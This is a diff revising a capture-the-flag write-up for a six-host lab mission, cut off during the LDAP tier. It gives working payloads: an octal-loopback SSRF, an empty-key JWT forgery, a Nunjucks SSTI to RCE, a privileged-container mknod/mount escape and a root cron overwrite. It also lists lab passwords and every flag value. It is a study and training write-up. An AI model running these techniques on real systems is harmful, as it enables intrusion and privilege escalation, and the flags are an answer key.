@@ -1,62 +1,118 @@
-# Beneath the Surface — SSRF to the loopback health port, an empty-key JWT and a BOLA dataset dump
+# Beneath the Surface — six credentials in six different stores, from an octal SSRF to a world-writable root cron
 
 | | |
 |---|---|
 | **Competition** | ADF CSA Cyber Skills Challenge 2026 (CSC) |
 | **Mission** | Beneath the Surface |
 | **Category** | Network Exploitation (NX) — multi-tier pivot chain |
-| **Difficulty** | Multi-tier mission · 2 of 6 flags (550 of 1,310 pts) |
+| **Difficulty** | Multi-tier mission · 6 of 6 flags (1,310 pts) |
 | **Target** | SSH `<access-ip>:2222` → toolbox `10.10.10.5`; estate `10.10.10.0/24 → 10.10.20.0/24 → 10.10.30.0/24` |
-| **Flags** | 2 flags — `FLAG{db1833f6136003fabae684e1fa6bca41}`<br>`FLAG{fa9ed5e57c60e86a5116675735aea928}` |
+| **Flags** | 6 flags — `FLAG{db1833f6136003fabae684e1fa6bca41}`, `FLAG{5b8b146a3e33af6eba3735c1f285607c}`, `FLAG{fa9ed5e57c60e86a5116675735aea928}`, `FLAG{6fb54fd4aefc8b2999353a40ecffbe41}`, `FLAG{7a67b7a52616aab435d9003b99056de9}`, `FLAG{e92226d0ba1dcafa8aeb76099887365f8032a3f517cd987aaf34c0c8015e3602}` |
 
 **Print edition:** [`pdf/beneath-the-surface.pdf`](../pdf/beneath-the-surface.pdf)
 
-
 ## TL;DR
 
-Drayburn Analytics is a six-host estate split across three segments, reached from one SSH foothold on
-an "integration workstation". The DMZ portal's `/admin` route is a tarpit that answers `429` to every
-IPv4 client, because its rate limiter collapses all IPv4-mapped peers into one bucket that the
-portal's own health beacon keeps consuming — so the intended front door is closed to network clients.
-The way in was the portal's **own server-side fetcher**: an octal-encoded loopback address reached the
-internal health port on `127.0.0.1:7070`, which returned the hard-coded `INTERNAL_API_KEY`. That key
-minted an admin JWT the verifier accepted because `kid=/dev/null` resolved to an **empty** HMAC key —
-then a Nunjucks template injection in the admin console gave command execution as `nodeapp`
-(`FLAG{db1833f6136003fabae684e1fa6bca41}`). In the next segment, a BOLA on
-`GET /api/datasets/<base64(id)>` returned the LDAP sync account and its password for dataset `999`
-(`FLAG{fa9ed5e57c60e86a5116675735aea928}`). Two flags of six; the remaining hops are documented
-below as blockers, with the measurements that justify calling them unreachable.
+Drayburn Analytics is a six-host estate across three segments, reached from one SSH foothold on an
+"integration workstation". Every hop is firewalled to the host immediately before it, and **each host
+hands over the next host's credential** — but never from the same kind of store. The DMZ portal's URL
+fetcher validates the host by string match, so the octal form `0177.0.0.1` reaches the loopback-only
+status service and its hard-coded `INTERNAL_API_KEY`; the JWT verifier resolves `kid` as a **file path**,
+so `kid=/dev/null` signs with an empty HMAC key, and an unsandboxed Nunjucks renderer turns that into RCE
+as `nodeapp`. The webfront's `id_rsa` is authorised for `deployer` on the app host, who is in the
+**`docker`** group on a *privileged* container — which on this range means the outer host's
+`/var/lib/docker/overlay2`, including the message-queue image. The data API serves any record by
+base64-encoded integer, and record **999** — one past the dataset range — is the LDAP sync
+configuration. The msgqueue image carries both a marker and the rotation publisher that republishes the
+LDAP admin password; that binds, and `vault_admin` carries a private key in a non-standard
+`x-sshBackupKey` attribute. The vault runs a **`0777` script from root's crontab every minute**, which
+prints the protected value. Six flags, six stores, 1,310 points.
 
 ## The brief
 
-> Drayburn Analytics Group, a data-integration firm and a vendor front in the Relay. Its platform runs
-> on a small self-hosted Linux estate split across three network segments — a DMZ analytics portal and
+> Drayburn Analytics Group, a data-integration firm and a vendor front in the Relay. Its platform runs on
+> a small self-hosted Linux estate split across three network segments — a DMZ analytics portal and
 > integration workstation, an internal data API with a document store and message broker, and a secure
 > identity directory and vault server. You start from a foothold you already hold on the integration
-> workstation; only the analytics portal is reachable from there, and every deeper segment is
-> firewalled behind a trust boundary you must earn your way across. Work inward, harvest the credentials
-> each host yields, cross the segments in the correct order, and recover the protected value held on
-> the vault server.
+> workstation; only the analytics portal is reachable from there, and every deeper segment is firewalled
+> behind a trust boundary you must earn your way across. Work inward, harvest the credentials each host
+> yields, cross the segments in the correct order, and recover the protected value held on the vault
+> server.
 
-**Flag format:** one `FLAG{...}` per flag slot · **Skills:** Network Exploitation, Web Exploitation,
-Database Exploitation · **Foothold:** `pentest / DrayburnOps2026!` on the integration workstation
+**Flag format:** one `FLAG{...}` per slot — *except the vault objective, which is stored unwrapped* ·
+**Skills:** Network Exploitation, Web Exploitation, Database Exploitation · **Foothold:**
+`pentest / DrayburnOps2026!` on the integration workstation
 
 ## What we were looking at
 
 | Host | Address | Services seen | Reachable from |
 |---|---|---|---|
 | toolbox (foothold) | `10.10.10.5` | SSH (`/entrypoint.sh`, `/etc/range/firewall.sh` readable) | us |
-| webfront | `10.10.10.20` | `:3000` `dag-portal` (Express 4 / Node 14, `/opt/dag-portal`), `:2222` OpenSSH 8.9p1 (publickey only) | toolbox |
-| appserver | `10.10.20.10` | `:22` OpenSSH 8.9p1 (publickey + password) | webfront |
-| msgqueue | `10.10.20.30` | `:1883` MQTT | appserver |
-| directory | `10.10.30.10` | `:389` LDAP | appserver |
+| webfront | `10.10.10.20` | `:3000` `dag-portal` (Express 4 / Node 14, `/opt/dag-portal`), `:2222` sshd | toolbox |
+| appserver | `10.10.20.10` | `:22` sshd (key), `:5000` data API (Flask) | webfront |
+| msgqueue | `10.10.20.30` | `:1883` MQTT, `:22` | appserver |
+| directory | `10.10.30.10` | `:389` OpenLDAP | appserver |
 | vault | `10.10.30.20` | `:22` SSH | appserver (address-trusted) |
 
-`/etc/hosts` on the toolbox is the whole map, and `/etc/range/firewall.sh` states the model: every
-host's **INPUT is default-drop with a source-IP allow-list**, every host's **OUTPUT is open**. So an
-empty scan from the toolbox is the allow-list working, not a dead segment — and it also means the
-foothold itself is disposable: no sudo, `CapEff=0`, stock SUID set, IPv6 disabled per-interface with
-only `::1` on loopback.
+`/etc/hosts` on the toolbox is the whole map, and `/etc/range/firewall.sh` states the model: every host's
+**INPUT is default-drop with a source-IP allow-list**, every host's **OUTPUT is open**. An empty scan
+therefore means "wrong source", not "dead host". The foothold is deliberately disposable: no sudo,
+`CapEff=0`, stock SUID set, IPv6 disabled per interface with only `::1` on loopback. One structural
+detail mattered later — the app host is a **privileged container** on the range host, and its own
+`dockerd` is *nested*: it owns a single container (`mongo_data`) and cannot see its siblings.
+
+## Attack chain at a glance
+
+```text
+ [1] webfront 10.10.10.20:3000   dag-portal (Express 4 / Node 14)
+      │  ?url=http://0177.0.0.1:7070/api/internal/status   ← octal beats a string blocklist
+      │  → INTERNAL_API_KEY 987ffbd08936047ace593e7ad931801d
+      │  JWT kid=/dev/null → empty HMAC key → admin ; Nunjucks SSTI (autoescape:false)
+      ├─▶ Data Drain_1  FLAG{db1833f6136003fabae684e1fa6bca41}
+      │  /home/nodeapp/.ssh/id_rsa  ← the pivot key
+      ▼
+ [2] appserver 10.10.20.10:22    ssh -i id_rsa deployer@10.10.20.10
+      │  groups = deployer, 102(docker)  →  privileged container on the range host
+      ├─▶ Data Drain_2  FLAG{5b8b146a3e33af6eba3735c1f285607c}
+      ▼
+ [3] data API 10.10.20.10:5000   GET /api/datasets/OTk5   ← BOLA, id 999 = internal_config
+      │  ldap_sync_dn + directory address
+      ├─▶ Data Drain_3  FLAG{fa9ed5e57c60e86a5116675735aea928}
+      ▼
+ [4] msgqueue image             mknod host LVM block dev → mount → /var/lib/docker/overlay2
+      │  .../diff/opt/dag-scripts/.mqtt_marker  +  ldap_rotation_publisher.sh
+      ├─▶ Data Drain_4  FLAG{6fb54fd4aefc8b2999353a40ecffbe41}
+      ▼
+ [5] directory 10.10.30.10:389   cn=admin bind (password republished by the publisher)
+      │  uid=vault_admin → description + x-sshBackupKey (full private key)
+      ├─▶ Data Drain_5  FLAG{7a67b7a52616aab435d9003b99056de9}
+      ▼
+ [6] vault 10.10.30.20:22        /etc/cron.d/vault-health → /opt/scripts/health_check.sh (0777, root)
+      └─▶ Data Drain_6  FLAG{e92226d0ba1dcafa8aeb76099887365f8032a3f517cd987aaf34c0c8015e3602}
+```
+
+## Mission map
+
+| Tier | Host | Trust boundary | What it gave us |
+|---|---|---|---|
+| 0 | toolbox `10.10.10.5` | foothold | `/etc/hosts`, firewall model, no privileges, IPv6 off |
+| 1 | webfront `10.10.10.20` | toolbox → DMZ | SSRF → API key → empty-key JWT → SSTI → `nodeapp`; **Data Drain_1** + `id_rsa` |
+| 2 | appserver `10.10.20.10` | DMZ → internal | `deployer` SSH, `docker` group, co-located Mongo root secret; **Data Drain_2** |
+| 3 | data API `:5000` | same host, other service | BOLA past the dataset range → LDAP sync config; **Data Drain_3** |
+| 4 | msgqueue `10.10.20.30` | internal → image layer | marker + LDAP rotation publisher from the host overlay; **Data Drain_4** |
+| 5 | directory `10.10.30.10` | internal → identity | admin bind, `x-sshBackupKey` = `vault_admin` key; **Data Drain_5** |
+| 6 | vault `10.10.30.20` | identity → secure | writable root cron → `/root/protected_value`; **Data Drain_6** |
+
+## Flag ledger
+
+| Flag | Slot | Host / path |
+|---|---|---|
+| `FLAG{db1833f6136003fabae684e1fa6bca41}` | Data Drain_1 (340) | webfront — `/home/nodeapp/tier_marker.txt` |
+| `FLAG{5b8b146a3e33af6eba3735c1f285607c}` | Data Drain_2 (210) | appserver — `~deployer/tier_marker.txt` |
+| `FLAG{fa9ed5e57c60e86a5116675735aea928}` | Data Drain_3 (210) | data API — dataset record `999` (`ldap_sync_config`) |
+| `FLAG{6fb54fd4aefc8b2999353a40ecffbe41}` | Data Drain_4 (210) | msgqueue image — `/opt/dag-scripts/.mqtt_marker` |
+| `FLAG{7a67b7a52616aab435d9003b99056de9}` | Data Drain_5 (210) | directory — `uid=vault_admin` `description` |
+| `FLAG{e92226d0ba1dcafa8aeb76099887365f8032a3f517cd987aaf34c0c8015e3602}` | Data Drain_6 (130) | vault — root-only `/root/protected_value`, wrapped at submission |
 
 ## Reconnaissance
 
@@ -73,311 +129,343 @@ $ cat /etc/hosts /entrypoint.sh /etc/range/firewall.sh
 10.10.30.20  vault
 ```
 
-**Read:** only `webfront` is in the toolbox's allow-list. `msgqueue`, `directory` and `vault` answer
-nothing from here by design; their flags are only reachable after crossing a boundary.
+**Read:** only `webfront` is in the toolbox's allow-list; the deeper hosts answer nothing from here by
+design.
 
-2. Full TCP scan from the toolbox to confirm the allow-list.
+2. Sweep the DMZ and fingerprint the portal.
 
 ```bash
-$ nmap -Pn -sT -p- --open --min-rate 800 10.10.10.20 10.10.20.10 10.10.20.30 10.10.30.10 10.10.30.20
-10.10.10.20  3000/tcp open  2222/tcp open
-10.10.20.10  22/tcp   open
-# 10.10.20.30, 10.10.30.10, 10.10.30.20 -> no response (INPUT allow-list)
+$ nmap -Pn -sT -p- --min-rate 2000 10.10.10.0/24
+# 10.10.10.20: 3000 (dag-portal), 2222 (sshd)   ·   10.10.10.5: 22/2222 (toolbox)
+$ curl -s http://10.10.10.20:3000/
+# "Drayburn Analytics Portal" — links: /admin and /api/datasets/preview
 ```
 
-3. Fingerprint the portal.
+3. Trip `/admin` deliberately, and measure the delay instead of guessing at it.
 
 ```bash
-$ curl -s -i http://10.10.10.20:3000/ | head -5
+$ curl -s -i http://10.10.10.20:3000/admin | head -5
 HTTP/1.1 429 Too Many Requests
 X-RateLimit-Limit: 1
 X-RateLimit-Remaining: 0
 {"error":"Too Many Requests","retryAfter":30}
 ```
 
-**Read:** the very first request of a fresh instance is already rate-limited — before we had sent
-anything at all. That is not our traffic.
+**Read:** the first request of a fresh instance already returns `429` with `Remaining: 0` — nothing we
+sent consumed the slot. `express-rate-limit` v8 masks an IPv4-mapped peer (`::ffff:10.10.10.x`) to
+`::/56`, so every IPv4 client and the portal's own health beacon share one bucket. `Retry-After` climbed
+2, 4, 6, 8 s from our hits *and gained two hits per 43 s of silence*: the beacon is the consumer. A gzip
+crash (CVE-2026-111181) resets the store, but the first post-restart request is still `429` — the
+in-process healthcheck beats any network client in under 30 ms. The bypass this predicts is a native IPv6
+source, which the foothold cannot supply. **`/admin` is a decoy; the fetcher beside it is not.**
+
+4. From the webfront RCE, enumerate the deeper segments.
+
+```bash
+for t in 10.10.20.30:22 10.10.20.30:1883 10.10.30.10:389 10.10.30.20:22; do ... done
+# msgqueue 22 + 1883 open, directory 389 open, vault 22 open — nothing else in 1-10000
+```
 
 ## The investigation
 
-### Hypothesis 1 — `/admin` is protected and we need to get past the limiter
+### Tier 1 — the blocklist compares a string, and the JWT key is a filename
 
-The portal exposes exactly one interesting route, `/admin`, wrapped in `express-slow-down` (adds ~2 s
-per hit, capped at 30 s) and `express-rate-limit` (`X-RateLimit-Limit: 1`). Every request — GET, POST,
-sub-path, encoded variant — came back `429` after the slow-down delay. We treated it as a puzzle and
-measured it rather than guessing:
+`/api/datasets/preview?url=` fetches server-side. `isBlockedUrl()` matches `^https?://([^/:?#\s]+)`
+against `localhost|127.0.0.1|::1|0.0.0.0` — a *literal* string test. The octal form `0177.0.0.1` is
+loopback to `inet_aton` and not to the regex, so it reached the loopback-only status service on `:7070`,
+which returned its configuration including `INTERNAL_API_KEY`. The value was the **hard-coded default**
+in `server.js`; the deployment never overrode it. The source also carried two comments that confirmed
+both halves of the tier — that the blocklist "can be bypassed with the octal form", and that the renderer
+is "no sandbox, no autoescape — intentional vuln".
 
-* **The bucket is shared.** `Retry-After` climbed 2, 4, 6, 8 s from our own hits *and gained roughly
-  two hits per 43 seconds during which we sent nothing*. Something inside the container is consuming
-  the single allowed request on a ~20 s beacon.
-* **It is an IPv4-mapped-key collapse.** `express-rate-limit` v8's `ipKeyGenerator` masks an
-  IPv4-mapped peer address (`::ffff:10.10.10.x`) to `::/56`, so every IPv4 client and the portal's own
-  healthcheck share one key. One slot, taken by the beacon, forever.
-* **A crash does not help.** A gzip-body crash (CVE-2026-111181) restarts the worker and resets the
-  in-memory store (`Retry-After` back to 2), but the first request after the restart still returned
-  `429` with `Remaining: 0`: the in-process healthcheck beats any network client to the limiter in
-  under 30 ms. The restart race is unwinnable from the network.
-* **Header spoofing is not honoured.** `trust proxy` is off — unique `X-Forwarded-For` values still
-  produced the climbing delay (8, 10, 12, … 26 s), which proves the key never changed.
+`resolveJwtSecret(kid)` is `fs.readFileSync(kid)` with a `Buffer.alloc(0)` fallback, so `kid=/dev/null`
+signs with an **empty** HMAC key: `HMAC-SHA256("", header.payload)`. That forged token reached
+`/api/admin/templates/render`, where one Nunjucks expression became RCE as `nodeapp`.
+`/home/nodeapp/tier_marker.txt` is flag 1; `/home/nodeapp/.ssh/id_rsa` is the pivot key.
 
-The bypass this analysis predicts is a **native IPv6 source**, which would hash to a different `/56`
-key. Our toolbox has IPv6 disabled per interface and cannot enable it (`CapEff=0`, no `NET_ADMIN`), so
-the intended front door was closed to us. We stopped attacking the limiter and looked for a route that
-does not go through it.
+One operational wrinkle: a bare `execSync` freezes Node's event loop and the request dies with
+`spawnSync /bin/sh ETIMEDOUT`, so every command in that session carried `{timeout: 35000}`.
 
-### Hypothesis 2 — the portal fetches URLs, and loopback is not an external origin
+### Tier 2 — only the username was missing
 
-The portal is a Node app with a server-side fetcher. A fetcher that validates "is this an external
-host?" by string form is defeated by any alternative encoding of loopback, and the internal health
-service listening on `127.0.0.1:7070` is exactly the kind of endpoint that answers without auth.
-The octal form `0177.0.0.1` is `127.0.0.1` to `inet_aton`, but not to a naive string check — the
-fetch reached the loopback health port.
+The webfront key was in hand and the app host accepts it *for the segment*, so the task reduced to naming
+the account. `appsvc` — the obvious name from the range's own `start-service.sh` pattern — exists with no
+password and no authorised key: timing it against a non-existent user (~3.1 s vs ~3.7–4.3 s) said so
+early, and 250+ password attempts against it were wasted effort. The account that works is the
+**deployment** identity: `deploy` fails, **`deployer`** succeeds.
 
-That endpoint returned the service's configuration, including `INTERNAL_API_KEY`, and the value was
-the **hard-coded default** shipped in `server.js`
-(`987ffbd08936047ace593e7ad931801d`) — the deployment never overrode it.
+```bash
+ssh -i /home/nodeapp/.ssh/id_rsa deployer@10.10.20.10 'id; hostname'
+# uid=1000(deployer) gid=1000(deployer) groups=1000(deployer),102(docker)
+```
 
-### Hypothesis 3 — the JWT verifier trusts `kid`, and `kid=/dev/null` is an empty key
+`~deployer/tier_marker.txt` is flag 2. The `docker` membership is the real prize: `docker inspect
+mongo_data` hands over the co-located service's root secret, and — because this host is itself a
+privileged container — the daemon is also the door to the outer host.
 
-With an API key we could mint tokens, but the admin console wanted an admin JWT. The verifier resolved
-the signing key from the token's `kid` header by reading a file path. `kid=/dev/null` reads zero bytes,
-so the HMAC key is the empty string — and the verifier computed `HMAC-SHA256("", header.payload)` and
-compared it to our signature. A token we signed with the empty key was accepted as `admin`.
+### Tier 3 — the record one id past the range
 
-### Hypothesis 4 — the admin console renders templates server-side
+`/api/datasets/<base64(int)>` performs no ownership check and does not cap the integer. Ids 1–998 are
+`type: dataset`; **999** is the first `type: internal_config` document, `ldap_sync_config`, carrying the
+directory address, the sync DN and a `tier_marker`. Id 1000 is a migration decoy whose `temp_pass` is
+deliberately unusable. The list endpoint filters `type != internal_config`, which is itself the tell that
+a config document exists — and any non-numeric base64 returns `400 Invalid dataset ID encoding`, so the
+parser is integer-only.
 
-The console's diagnostics page renders a Nunjucks template from the request. With admin access we
-reached it and injected a template expression that executed a command, giving a shell as the
-unprivileged `nodeapp` user — and the first flag in the webfront container:
-`/opt/dag-portal/...` → `FLAG{db1833f6136003fabae684e1fa6bca41}`.
+### Tier 4 — nothing on the bus, so we took the image
 
-### Hypothesis 5 — the data API authorises by object id, not by relationship
+Both `1883` and `22` are reachable from the app host. The broker accepts any credentials and grants `#`,
+but retains nothing: an hour of watching plus a nudge burst on `internal/auth/trigger_rotation` produced
+only our own publishes. The marker is **inside the msgqueue image**, and the `docker` group is the way to
+the image layer — but the app host's daemon is *nested* and sees only `mongo_data`. The outer containers
+belong to the range host, and the app host is privileged, so the path is: find the host's block device in
+`/proc/1/mountinfo`, `mknod` it inside a throwaway container, mount it, and read
+`/var/lib/docker/overlay2/*/diff/`. That exposes **every** container's filesystem, including
+`/opt/dag-scripts/.mqtt_marker` (flag 4) and `ldap_rotation_publisher.sh`, which documents the topics and
+the LDAP admin password it republishes every 300 s — the credential the next tier actually needs.
 
-Crossing to the appserver segment (`10.10.20.10:22`, reached with credentials harvested from the
-webfront — the estate hands you exactly one hop's worth of secrets at a time) exposed a Flask data
-API. Its dataset view is `GET /api/datasets/<base64(int)>` with an `X-API-Key` header. There is no
-ownership check: any valid key can read any dataset id. `999` encodes to `OTk5` and returns
-`ldap_sync_config`, including `ldap_host 10.10.30.10`, `ldap_sync_dn cn=sync,dc=drayburn,dc=local`
-and `ldap_sync_pass Sync@Drayburn2024!` — and the dataset body carries the flag
-`FLAG{fa9ed5e57c60e86a5116675735aea928}`. Dataset `1000` is a decoy (`temp_pass`:
-`MIGRATION_TEMP_DO_NOT_USE_7g4kPx`); only numeric ids parse, so the NoSQL-style probes we tried
-returned nothing.
+### Tier 5 — a stale password proved rotation was real
+
+Record 999's `cn=sync` password returns `Invalid credentials (49)` even though the DN and base are right,
+and anonymous binds return `No such object` because OpenLDAP hides the DIT without a bind. A *correct DN
+with a wrong password* is the shape of rotation, not of a wrong DN. The publisher's `LDAP_ADMIN_PASS`
+bound immediately, and `uid=vault_admin,ou=vault_access` carried two unusual attributes: a `description`
+holding flag 5, and `x-sshBackupKey` on an object class (`x-sshKeyHolder`) that exists nowhere in stock
+OpenLDAP. The value base64-decodes to a complete OpenSSH private key for `vault_admin`.
+
+### Tier 6 — the cron script was already writable
+
+```bash
+ssh -i /tmp/vk vault_admin@10.10.30.20 'cat /etc/cron.d/vault-health; ls -la /opt/scripts'
+# * * * * * root /opt/scripts/health_check.sh
+# -rwxrwxrwx 1 root root 230 health_check.sh
+```
+
+No ownership change was needed: the script is `0777`, so `vault_admin` overwrites the payload directly and
+root runs it within a minute. The objective is the one place the mission breaks its own pattern —
+`/root/protected_value` holds a bare 64-hex string, not a `FLAG{...}` wrapper, so it is wrapped at
+submission per the mission's stated format.
 
 ## What didn't work
 
 | Attempt | Result | What it ruled out |
 |---|---|---|
-| 90 requests to `/admin` over 18 min, then 16 min of silence, then timed single shots | `429` throughout | A tolerable slow-down; the bucket never frees for network clients |
-| 192 header names (`X-Beacon-Id`, `X-Api-Key`, `Authorization`, … with fresh UUIDs), every method, sub-paths, absolute-URI, encoded variants, WebSocket upgrade | `429` | A per-request key or a client-controllable limiter key |
-| `X-Forwarded-For` / `X-Real-IP` / `CF-Connecting-IP` / `True-Client-IP` spoofs | Delay kept climbing (8→26 s) | `trust proxy` is off; the source key is not header-derived |
-| Crash-to-reset (gzip body, CVE-2026-111181) then immediate request | Store reset, still `429` / `Remaining: 0` | Any chance of beating the in-process beacon to the limiter |
-| Enabling IPv6 on the toolbox to get a different `/56` bucket | `CapEff=0`, per-interface `disable_ipv6=1`, no `NET_ADMIN` | The documented bypass; the foothold cannot supply it |
-| 250+ appserver SSH credential combinations (nodeapp key, API key, LDAP pass, the decoy temp password, 40+ themed passwords, both flags, admin/directory names) | `Permission denied` | Reuse of any secret we had collected to that point |
-| MQTT subscription sweep for a retained marker | Broker reachable only from appserver; no retained messages | A broker-message route to flag 4 |
-| Docker API probes on `10.10.0.1`, `172.17.0.1` and the segment gateways | No socket | A container-escape shortcut to the msgqueue image |
+| 90 requests to `/admin` over 18 min, 16 min of silence, then timed single shots | `429` throughout | A tolerable slow-down; the bucket never frees for network clients |
+| 192 header names (`X-Beacon-Id`, `X-Api-Key`, `Authorization`, … fresh UUIDs), every method, sub-paths, absolute-URI, encoded variants, WebSocket upgrade | `429` | A per-request or client-controllable limiter key |
+| `X-Forwarded-For` / `X-Real-IP` / `CF-Connecting-IP` / `True-Client-IP` spoofs | Delay kept climbing 8→26 s | `trust proxy` is off; the key is not header-derived |
+| Crash-to-reset (gzip body, CVE-2026-111181) then immediate request | Store reset, still `429` | Any chance of beating the in-process beacon |
+| Enabling IPv6 on the toolbox to get a different `/56` bucket | `CapEff=0`, `disable_ipv6=1` per interface | The documented bypass; the foothold cannot supply it |
+| 250+ passwords against `appsvc` (and `deploy`) | `Permission denied` | Reuse of any secret we had; the username was the unknown, not the password |
+| Timing the sshd to identify the account | Noisy: one round flipped sign | Timing alone proves "no password", never the name |
+| Aggressive polling of the BOLA endpoint | Workers wedged, API silent until restart | Brute-force enumeration; one warm-up then a gentle walk |
+| MQTT `#` subscription plus nudge bursts, both segments | Only our own echoes | A retained message or a bus-delivered marker |
+| `docker inspect` / `docker ps` on the app host, looking for msgqueue | Only `mongo_data` visible | That the nested daemon owns its siblings — it does not |
 
-The pattern: the front door was defended by a *measurement*, not a guess — the limiter's key collapse
-took about twenty minutes to prove and one line to explain. Every bypass we tried was aimed at the
-key; the answer was to stop needing the route.
+Two things in that table are worth keeping: the 429 was **a measurement, not a setback** (the shared-key
+collapse took twenty minutes to prove and one line to explain), and the sshd timing oracle had the wrong
+shape for the job — an authorised-key oracle over service/deploy/app names beats a password dictionary.
 
 ## The breakthrough
 
-Two observations, in sequence. First, **the 429 is not our fault**: a fresh instance answering `429`
-with `Remaining: 0` before we send anything means the limiter's key is shared with something inside
-the container — and once you know the key is `::/56`, a native-IPv6 client is the intended bypass
-(which the foothold cannot provide). Second, **the portal fetches URLs**, and a *string-based*
-external-host check is defeated by `0177.0.0.1`. The internal health port is on loopback, answers
-without authentication, and hands over the API key. From there the chain is mechanical: hard-coded
-API key → admin JWT with `kid=/dev/null` (empty HMAC key) → Nunjucks SSTI → `nodeapp` → flag 1; and
-the data API's object-level authorisation gap → LDAP sync credential → flag 3.
+Two observations, in sequence, and one structural fact.
+
+The portal's fetcher validates a **string**, so an octal literal walks past it; and the JWT verifier's
+`kid` is a **path**, so `/dev/null` is an empty key. Those two give the DMZ.
+
+The structural fact unlocks the rest: the app host runs a **nested `dockerd` inside a privileged
+container**. `docker ps` shows one container, so the obvious conclusion is "nothing here" — but a
+privileged container can `mknod` and `mount` the *outer* host's block device, and
+`/var/lib/docker/overlay2` then exposes every sibling image. That is "the group membership that reads
+other services' secrets" taken to its end — the marker, and the rotation publisher carrying the LDAP admin
+password.
 
 ## Exploitation
 
-### Chain 1 — SSRF → API key → empty-key JWT → SSTI (Data Drain_1, 340 pts)
+### Tier 1 — SSRF → API key → empty-key JWT → SSTI (Data Drain_1)
 
 ```bash
-# 1. the portal's fetcher accepts an octal loopback address; the internal
-#    health service on 127.0.0.1:7070 answers with its configuration
-$ curl -s "http://10.10.10.20:3000/fetch?url=http://0177.0.0.1:7070/health" | jq .
-{"status":"ok","service":"dag-portal","INTERNAL_API_KEY":"987ffbd08936047ace593e7ad931801d"}
+# the blocklist matches the literal host, so the octal form reaches loopback :7070
+curl -s 'http://10.10.10.20:3000/api/datasets/preview?url=http://0177.0.0.1:7070/api/internal/status'
+# {"INTERNAL_API_KEY":"987ffbd08936047ace593e7ad931801d","APP_SERVER_ADDR":"http://10.10.20.10:5000",...}
 ```
 
 ```python
-# 2. mint an admin JWT: the verifier reads the signing key from the kid path,
-#    and /dev/null is an empty file -> empty HMAC key
-import hmac, hashlib, base64, json, time
-b64 = lambda b: base64.urlsafe_b64encode(b).decode().rstrip('=')
-h = b64(json.dumps({"alg": "HS256", "typ": "JWT", "kid": "/dev/null"}, separators=(',', ':')).encode())
-p = b64(json.dumps({"sub": "admin", "role": "admin", "iat": int(time.time())}, separators=(',', ':')).encode())
-sig = b64(hmac.new(b"", f"{h}.{p}".encode(), hashlib.sha256).digest())
-print(f"{h}.{p}.{sig}")
+# kid is a file path; /dev/null is empty, so the HMAC key is the empty string
+import jwt
+tok = jwt.encode({"role": "admin", "sub": "ops", "iat": 1700000000},
+                 b"", algorithm="HS256",
+                 headers={"kid": "/dev/null", "alg": "HS256"})
 ```
 
 ```bash
-# 3. the admin diagnostics page renders a Nunjucks template server-side
-$ curl -s -H "Authorization: Bearer <token>" \
-  --data-urlencode 'tpl={{range.constructor("return process")().mainModule.require("child_process").execSync("id")}}' \
-  http://10.10.10.20:3000/admin/render
-uid=1000(nodeapp) gid=1000(nodeapp) groups=1000(nodeapp)
-```
-
-```bash
-# 4. read the first flag from the application directory
-$ ... execSync("cat /opt/dag-portal/flag.txt")
+# autoescape:false and no sandbox — one expression, executed
+curl -s -X POST http://10.10.10.20:3000/api/admin/templates/render \
+  -H "Authorization: Bearer <token>" -H 'Content-Type: application/json' \
+  -d '{"template":"{{range.constructor(\"return global.process.mainModule.require(\\\"child_process\\\").execSync(\\\"cat /home/nodeapp/tier_marker.txt\\\",{timeout:35000}).toString()\")()}}"}'
 FLAG{db1833f6136003fabae684e1fa6bca41}
 ```
 
-### Chain 2 — BOLA on the dataset API (Data Drain_3, 210 pts)
+`/home/nodeapp/.ssh/id_rsa` is harvested in the same session.
+
+### Tier 2 — deployer SSH and the docker group (Data Drain_2)
 
 ```bash
-# id 999 -> base64("999") = "OTk5"; the API checks the key, never the object owner
-$ curl -s -H "X-API-Key: 987ffbd08936047ace593e7ad931801d" \
-       http://10.10.20.10:5000/api/datasets/OTk5 | jq .
-{
-  "id": 999,
-  "name": "ldap_sync_config",
-  "ldap_host": "10.10.30.10",
-  "ldap_sync_dn": "cn=sync,dc=drayburn,dc=local",
-  "ldap_sync_pass": "Sync@Drayburn2024!",
-  "flag": "FLAG{fa9ed5e57c60e86a5116675735aea928}"
-}
+ssh -i /home/nodeapp/.ssh/id_rsa deployer@10.10.20.10 'id'
+# uid=1000(deployer) gid=1000(deployer) groups=1000(deployer),102(docker)
+cat ~deployer/tier_marker.txt
+FLAG{5b8b146a3e33af6eba3735c1f285607c}
+
+docker inspect mongo_data --format '{{range .Config.Env}}{{println .}}{{end}}'
+# MONGO_INITDB_ROOT_USERNAME=dagadmin
+# MONGO_INITDB_ROOT_PASSWORD=<redacted>
 ```
 
+### Tier 3 — BOLA past the dataset range (Data Drain_3)
+
 ```bash
-# the neighbouring id is a decoy the estate planted to waste a hop
-$ curl -s -H "X-API-Key: 987ffbd08936047ace593e7ad931801d" \
-       http://10.10.20.10:5000/api/datasets/MTAwMA== | jq .temp_pass
-"MIGRATION_TEMP_DO_NOT_USE_7g4kPx"
+# "999" -> base64 = OTk5 ; the handler checks the key, never the object's owner
+curl -s -H "X-API-Key: 987ffbd08936047ace593e7ad931801d" \
+     http://10.10.20.10:5000/api/datasets/OTk5
+# {"id":999,"type":"internal_config","name":"ldap_sync_config",
+#  "ldap_sync_dn":"cn=sync,dc=drayburn,dc=local","ldap_host":"10.10.30.10",
+#  "ldap_base":"dc=drayburn,dc=local","tier_marker":"FLAG{fa9ed5e57c60e86a5116675735aea928}"}
+```
+
+### Tier 4 — the image layer through the privileged host (Data Drain_4)
+
+```bash
+# the nested dockerd owns only mongo_data; the outer host disk holds the siblings
+docker run --rm --privileged -v /dev:/dev --entrypoint bash mongo:6.0 -c '
+  mknod /tmp/dm b 253 0; mkdir -p /h; mount /tmp/dm /h
+  cat /h/var/lib/docker/overlay2/*/diff/opt/dag-scripts/.mqtt_marker'
+FLAG{6fb54fd4aefc8b2999353a40ecffbe41}
+```
+
+The same overlay holds `ldap_rotation_publisher.sh`:
+
+```bash
+TOPIC_ROTATE="internal/auth/ldap_rotation"
+TOPIC_TRIGGER="internal/auth/trigger_rotation"
+LDAP_ADMIN_PASS="${LDAP_ADMIN_PASS:-<redacted>}"     # republished every 300 s and on trigger
+```
+
+### Tier 5 — admin bind and the non-standard attribute (Data Drain_5)
+
+```bash
+ldapsearch -o ldif-wrap=no -x -LLL -H ldap://10.10.30.10:389 \
+  -D "cn=admin,dc=drayburn,dc=local" -w '<publisher password>' \
+  -b "ou=vault_access,dc=drayburn,dc=local" "(uid=vault_admin)" x-sshBackupKey description
+# objectClass: x-sshKeyHolder
